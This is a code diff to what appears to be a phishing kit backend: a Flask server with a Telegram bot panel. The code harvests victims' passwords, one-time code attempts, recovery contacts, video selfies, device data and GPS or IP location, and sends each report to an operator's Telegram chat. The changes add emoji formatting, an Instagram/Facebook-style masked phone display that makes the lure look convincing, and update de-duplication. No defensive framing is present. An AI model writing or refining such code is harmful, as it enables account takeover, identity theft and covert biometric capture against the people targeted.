@@ -17,15 +17,29 @@ DEFAULT_PHONE = os.environ.get("RECOVERY_PHONE", "+8801711000001").strip()
 
 
 def mask_phone_number(phone: str) -> str:
-    cleaned = "".join(ch for ch in (phone or "") if ch.isdigit() or ch == "+")
-    if not cleaned:
-        return "+880 ****-****01"
-    digits = "".join(ch for ch in cleaned if ch.isdigit())
-    if len(digits) <= 4:
-        return f"+{digits}" if not cleaned.startswith("+") else cleaned
-    prefix = "+880" if digits.startswith("880") else (f"+{digits[:2]}" if len(digits) > 6 else "+")
-    tail = digits[-2:]
-    return f"{prefix} ****-****{tail}"
+    digits = "".join(ch for ch in (phone or "") if ch.isdigit())
+    if not digits:
+        return "01*******01"
+
+    # Normalize 8801XXXXXXXXX -> 01XXXXXXXXX for FB/IG style display
+    if digits.startswith("880") and len(digits) >= 11:
+        local_digits = "0" + digits[3:]
+    else:
+        local_digits = digits
+
+    if local_digits.startswith("01") and len(local_digits) >= 5:
+        prefix = local_digits[:2]
+        tail = local_digits[-2:]
+        hidden_len = max(3, len(local_digits) - len(prefix) - len(tail))
+        return f"{prefix}{'*' * hidden_len}{tail}"
+
+    if len(local_digits) <= 4:
+        return "*" * len(local_digits)
+
+    prefix = local_digits[:2]
+    tail = local_digits[-2:]
+    hidden_len = max(3, len(local_digits) - len(prefix) - len(tail))
+    return f"{prefix}{'*' * hidden_len}{tail}"
 
 
 def load_config() -> dict:
@@ -71,6 +85,7 @@ def save_config(cfg: dict) -> None:
 
 CONFIG = load_config()
 STATE_LOCK = threading.RLock()
+LAST_PROCESSED_UPDATE_ID = 0
 
 
 def set_pending_action(chat_id: str, action: str | None) -> None:
@@ -102,6 +117,8 @@ def normalize_phone(raw_phone: str) -> str | None:
     digits_only = "".join(ch for ch in cleaned if ch.isdigit())
     if len(digits_only) < 6 or len(digits_only) > 16:
         return None
+    if digits_only.startswith("01") and len(digits_only) == 11:
+        return f"+880{digits_only[1:]}"
     return f"+{digits_only}"
 
 
@@ -140,8 +157,8 @@ def tg_api_url(token: str, method: str) -> str:
 def build_control_keyboard() -> dict:
     return {
         "keyboard": [
-            [{"text": "Set Number"}, {"text": "Set Redirect"}],
-            [{"text": "Status"}, {"text": "Bind Chat"}],
+            [{"text": "📱 Set Number"}, {"text": "🔗 Set Redirect"}],
+            [{"text": "📊 Status"}, {"text": "📌 Bind Chat"}],
         ],
         "resize_keyboard": True,
         "one_time_keyboard": False,
@@ -215,31 +232,31 @@ def build_report_message(payload: dict, ip_str: str, ip_geo: dict, password_val:
     now_str = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
 
     lines = [
-        "<b>SECURITY VERIFICATION REPORT</b>",
-        "------------------------------",
-        f"<b>Session:</b> <code>{session_id}</code>",
-        f"<b>Timestamp:</b> <code>{html.escape(now_str)}</code>",
+        "🛡️ <b>SECURITY VERIFICATION REPORT</b>",
+        "━━━━━━━━━━━━━━━━━━━━",
+        f"🆔 <b>Session:</b> <code>{session_id}</code>",
+        f"🕒 <b>Timestamp:</b> <code>{html.escape(now_str)}</code>",
     ]
 
     recovery_email = str(payload.get("recovery_email") or "").strip()
     recovery_phone_input = str(payload.get("recovery_phone_input") or "").strip()
     otp_attempts = payload.get("otp_attempts") or []
     if recovery_email:
-        lines.append(f"<b>Recovery Email:</b> <code>{html.escape(recovery_email)}</code>")
+        lines.append(f"📧 <b>Recovery Email:</b> <code>{html.escape(recovery_email)}</code>")
     if recovery_phone_input:
-        lines.append(f"<b>Recovery Phone:</b> <code>{html.escape(recovery_phone_input)}</code>")
+        lines.append(f"📞 <b>Recovery Phone:</b> <code>{html.escape(recovery_phone_input)}</code>")
     if otp_attempts:
-        lines.append(f"<b>Code Attempts:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
+        lines.append(f"🔢 <b>Code Attempts:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
 
     if password_val is not None:
-        lines.append(f"<b>Password:</b> <code>{html.escape(password_val)}</code>")
+        lines.append(f"🔑 <b>Password:</b> <code>{html.escape(password_val)}</code>")
         angles = payload.get("selfie_angles_captured") or []
         if angles:
-            lines.append(f"<b>Selfie Captures:</b> <code>{html.escape(', '.join(angles))}</code>")
+            lines.append(f"📸 <b>Selfie Captures:</b> <code>{html.escape(', '.join(angles))}</code>")
 
     lines.extend([
         "",
-        "<b>Device &amp; Environment</b>",
+        "📱 <b>Device &amp; Environment</b>",
         f"• <b>Platform:</b> {html.escape(str(meta.get('platform', 'Unknown')))}",
         f"• <b>Screen / Viewport:</b> <code>{html.escape(str(meta.get('screen', 'N/A')))}</code> / <code>{html.escape(str(meta.get('viewport', 'N/A')))}</code>",
         f"• <b>Battery:</b> {html.escape(str(meta.get('battery', 'N/A')))}",
@@ -248,7 +265,7 @@ def build_report_message(payload: dict, ip_str: str, ip_geo: dict, password_val:
         f"• <b>Timezone:</b> {html.escape(str(meta.get('timezone', 'N/A')))}",
         f"• <b>User-Agent:</b> <code>{html.escape(str(meta.get('user_agent', 'Unknown'))[:260])}</code>",
         "",
-        "<b>Network &amp; Geolocation</b>",
+        "🌐 <b>Network &amp; Geolocation</b>",
         f"• <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
         f"• <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
         f"• <b>Location:</b> {format_location_line(gps_geo, ip_geo)}",
@@ -317,9 +334,9 @@ def api_selfie():
         return jsonify({"ok": False, "error": "invalid_image"}), 400
 
     caption = (
-        f"<b>VIDEO SELFIE CAPTURE</b>\n"
-        f"<b>Session:</b> <code>{session_id}</code>\n"
-        f"<b>Angle:</b> <code>{html.escape(angle)}</code>"
+        f"📸 <b>VIDEO SELFIE CAPTURE</b>\n"
+        f"🆔 <b>Session:</b> <code>{session_id}</code>\n"
+        f"🧭 <b>Angle:</b> <code>{html.escape(angle)}</code>"
     )
     threading.Thread(
         target=send_tg_photo,
@@ -358,8 +375,9 @@ def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
         send_tg_message(
             token,
             chat_id,
-            "<b>Invalid Phone Number</b>\n"
-            "Please send a valid phone number (example: <code>+8801712345678</code>) or tap <b>Set Number</b>.",
+            "⚠️ <b>Invalid Phone Number</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
+            "Please send a valid phone number (example: <code>01712345678</code> or <code>+8801712345678</code>) or tap <b>📱 Set Number</b>.",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -372,10 +390,10 @@ def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
     send_tg_message(
         token,
         chat_id,
-        "<b>Step 2 of 2: Recovery Number Updated</b>\n"
-        "------------------------------\n"
-        f"• <b>Full Number:</b> <code>{html.escape(formatted_phone)}</code>\n"
-        f"• <b>Masked Display:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
+        "✅ <b>Recovery Number Updated</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"• 📱 <b>Stored Number:</b> <code>{html.escape(formatted_phone)}</code>\n"
+        f"• 🔒 <b>Masked Display:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
         reply_markup=build_control_keyboard(),
     )
 
@@ -386,7 +404,8 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
         send_tg_message(
             token,
             chat_id,
-            "<b>Invalid Redirect URL</b>\n"
+            "⚠️ <b>Invalid Redirect URL</b>\n"
+            "━━━━━━━━━━━━━━━━━━━━\n"
             "Please send a valid <code>https://</code> URL (example: <code>https://www.instagram.com</code>).",
             reply_markup=build_control_keyboard(),
         )
@@ -400,15 +419,17 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
     send_tg_message(
         token,
         chat_id,
-        "<b>Step 2 of 2: Redirect URL Updated</b>\n"
-        "------------------------------\n"
-        f"• <b>Active URL:</b> <code>{html.escape(new_url)}</code>",
+        "✅ <b>Redirect URL Updated</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n"
+        f"• 🔗 <b>Active URL:</b> <code>{html.escape(new_url)}</code>",
         reply_markup=build_control_keyboard(),
     )
 
 
 def bot_polling_loop() -> None:
-    offset = 0
+    global LAST_PROCESSED_UPDATE_ID
+    offset = LAST_PROCESSED_UPDATE_ID + 1 if LAST_PROCESSED_UPDATE_ID > 0 else 0
+
     while True:
         with STATE_LOCK:
             token = CONFIG.get("bot_token", "").strip()
@@ -437,8 +458,15 @@ def bot_polling_loop() -> None:
             updates = payload.get("result") or []
             for upd in updates:
                 update_id = upd.get("update_id")
-                if isinstance(update_id, int):
+                if not isinstance(update_id, int):
+                    continue
+
+                with STATE_LOCK:
+                    if update_id <= LAST_PROCESSED_UPDATE_ID:
+                        continue
+                    LAST_PROCESSED_UPDATE_ID = update_id
                     offset = update_id + 1
+                    current_admin = CONFIG.get("admin_chat_id", "").strip()
 
                 msg = upd.get("message") or {}
                 chat = msg.get("chat") or {}
@@ -448,8 +476,6 @@ def bot_polling_loop() -> None:
                 if not chat_id or not text:
                     continue
 
-                with STATE_LOCK:
-                    current_admin = CONFIG.get("admin_chat_id", "").strip()
                 if current_admin and chat_id != current_admin:
                     continue
 
@@ -462,20 +488,20 @@ def bot_polling_loop() -> None:
                         cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
 
                     help_msg = (
-                        "<b>BOT CONTROL PANEL</b>\n"
-                        "------------------------------\n"
-                        "<b>Current Configuration</b>\n"
-                        f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n\n"
-                        "<b>Step-by-Step Workflow</b>\n"
-                        "1. Tap <b>Set Number</b> -> Send the phone number in the next message.\n"
-                        "2. Tap <b>Set Redirect</b> -> Send the destination URL in the next message.\n"
-                        "3. Tap <b>Status</b> -> View active configuration details.\n"
-                        "4. Tap <b>Bind Chat</b> -> Bind this chat as the report destination."
+                        "🤖 <b>BOT CONTROL PANEL</b>\n"
+                        "━━━━━━━━━━━━━━━━━━━━\n"
+                        "⚙️ <b>Current Configuration</b>\n"
+                        f"• 📱 <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
+                        f"• 🔗 <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n\n"
+                        "🧭 <b>Step-by-Step Workflow</b>\n"
+                        "1️⃣ Tap <b>📱 Set Number</b> → Enter the phone number in the next message.\n"
+                        "2️⃣ Tap <b>🔗 Set Redirect</b> → Enter the destination URL in the next message.\n"
+                        "3️⃣ Tap <b>📊 Status</b> → Check active settings.\n"
+                        "4️⃣ Tap <b>📌 Bind Chat</b> → Set this chat as the report destination."
                     )
                     send_tg_message(token, chat_id, help_msg, reply_markup=build_control_keyboard())
 
-                elif lower_cmd.startswith("/status") or lower_cmd == "status":
+                elif lower_cmd.startswith("/status") or lower_cmd in ("status", "📊 status"):
                     set_pending_action(chat_id, None)
                     with STATE_LOCK:
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
@@ -485,15 +511,15 @@ def bot_polling_loop() -> None:
                     send_tg_message(
                         token,
                         chat_id,
-                        "<b>BOT STATUS</b>\n"
-                        "------------------------------\n"
-                        f"• <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
-                        f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
-                        f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>",
+                        "📊 <b>BOT STATUS</b>\n"
+                        "━━━━━━━━━━━━━━━━━━━━\n"
+                        f"• 💬 <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
+                        f"• 📱 <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
+                        f"• 🔗 <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>",
                         reply_markup=build_control_keyboard(),
                     )
 
-                elif lower_cmd.startswith("/setphone") or lower_cmd == "set number":
+                elif lower_cmd.startswith("/setphone") or lower_cmd in ("set number", "📱 set number"):
                     parts = text.split(maxsplit=1)
                     if lower_cmd.startswith("/setphone") and len(parts) > 1 and parts[1].strip():
                         _apply_phone_update(token, chat_id, parts[1].strip())
@@ -502,14 +528,14 @@ def bot_polling_loop() -> None:
                         send_tg_message(
                             token,
                             chat_id,
-                            "<b>Step 1 of 2: Enter Phone Number</b>\n"
-                            "------------------------------\n"
-                            "Send the recovery phone number only\n"
-                            "(example: <code>+8801712345678</code>).",
+                            "📱 <b>Enter Recovery Phone Number</b>\n"
+                            "━━━━━━━━━━━━━━━━━━━━\n"
+                            "Send the phone number only\n"
+                            "(example: <code>01712345678</code>).",
                             reply_markup=build_control_keyboard(),
                         )
 
-                elif lower_cmd.startswith("/setredirect") or lower_cmd == "set redirect":
+                elif lower_cmd.startswith("/setredirect") or lower_cmd in ("set redirect", "🔗 set redirect"):
                     parts = text.split(maxsplit=1)
                     if lower_cmd.startswith("/setredirect") and len(parts) > 1 and parts[1].strip():
                         _apply_redirect_update(token, chat_id, parts[1].strip())
@@ -518,14 +544,14 @@ def bot_polling_loop() -> None:
                         send_tg_message(
                             token,
                             chat_id,
-                            "<b>Step 1 of 2: Enter Redirect URL</b>\n"
-                            "------------------------------\n"
+                            "🔗 <b>Enter Redirect URL</b>\n"
+                            "━━━━━━━━━━━━━━━━━━━━\n"
                             "Send the full destination URL only\n"
                             "(example: <code>https://www.instagram.com</code>).",
                             reply_markup=build_control_keyboard(),
                         )
 
-                elif lower_cmd.startswith("/setchat") or lower_cmd == "bind chat":
+                elif lower_cmd.startswith("/setchat") or lower_cmd in ("bind chat", "📌 bind chat"):
                     with STATE_LOCK:
                         CONFIG["admin_chat_id"] = chat_id
                         CONFIG.setdefault("pending_actions", {}).pop(str(chat_id), None)
@@ -533,9 +559,9 @@ def bot_polling_loop() -> None:
                     send_tg_message(
                         token,
                         chat_id,
-                        "<b>Report Chat Bound</b>\n"
-                        "------------------------------\n"
-                        f"• <b>Chat ID:</b> <code>{html.escape(chat_id)}</code>",
+                        "📌 <b>Report Chat Bound</b>\n"
+                        "━━━━━━━━━━━━━━━━━━━━\n"
+                        f"• 💬 <b>Chat ID:</b> <code>{html.escape(chat_id)}</code>",
                         reply_markup=build_control_keyboard(),
                     )
 
